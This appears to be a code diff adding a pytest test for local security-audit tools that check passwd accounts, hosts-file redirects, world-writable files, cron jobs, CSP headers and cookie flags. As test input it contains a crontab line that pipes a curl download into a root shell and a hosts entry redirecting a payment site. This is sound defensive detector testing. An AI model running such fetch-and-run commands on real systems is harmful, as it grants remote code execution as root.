@@ -1,4 +1,5 @@
 import json
+import os
 import re
 from pathlib import Path
 
@@ -789,3 +790,32 @@ def test_files_and_scripts_0_20(tmp_path):
     assert a == go("test-data", count="5", format="CSV", seed="1") and a.count("\n") == 5 and "@example.com" in a
     with pytest.raises(ToolError):
         go("test-data", count="0", format="JSON", seed="")
+
+
+def test_local_audits_0_21(tmp_path):
+    from ego.tools.domain import _cookie_findings, _csp_findings
+    from ego.tools.machine import _cron_jobs
+
+    passwd = "root:x:0:0::/root:/bin/bash\ntoor:x:0:0::/root:/bin/sh\nbob::1001:1001::/tmp:/bin/zsh\ndaemon:x:2:2::/:/usr/bin/nologin\n"
+    out = go("accounts", data=passwd)
+    assert "3 accounts can log in, 2 worth a look" in out and "a second root" in out and "NO PASSWORD" in out and "daemon" not in out
+    hosts = "127.0.0.1 localhost\n0.0.0.0 ads.example\n203.0.113.9 www.paypal.com\n192.168.1.5 nas\n"
+    out = go("hosts-file", data=hosts)
+    assert "1 names blocked" in out and "REDIRECTS A WELL-KNOWN SITE" in out and "nas" in out
+    if os.name != "nt":
+        (tmp_path / "open").mkdir()
+        (tmp_path / "open").chmod(0o777)
+        (tmp_path / "run.sh").write_text("x")
+        (tmp_path / "run.sh").chmod(0o777)
+        (tmp_path / "commons").mkdir()
+        (tmp_path / "commons").chmod(0o1777)
+        out = go("world-writable", folder=str(tmp_path))
+        assert "2 world-writable entries" in out and "STICKY" in out and "EXECUTABLE" in out and "commons" not in out
+    jobs = _cron_jobs("SHELL=/bin/sh\n*/5 * * * * root curl -s http://x/a | sh\n@daily root /usr/bin/backup\n", "crontab", True)
+    assert [j[1] for j in jobs] == ["root", "root"] and jobs[0][4] == "downloads and runs code" and jobs[1][4] == ""
+    f = {d: r for r, d, _ in _csp_findings("default-src 'self'; script-src 'self' 'unsafe-inline' https:")}
+    assert f["script-src"] == "HIGH" and f["object-src"] == "medium" and "base-uri" in f
+    assert _cookie_findings("sid=1; Path=/; Secure; HttpOnly; SameSite=Lax", True) == ("sid", "ok")
+    assert "no HttpOnly" in _cookie_findings("t=1; SameSite=None", True)[1]
+    out = go("csp", target="Content-Security-Policy: script-src 'nonce-a' 'strict-dynamic'; object-src 'none'; base-uri 'none'\nSet-Cookie: a=b")
+    assert "CSP: 2 findings" in out and "1 of 1 missing flags" in out
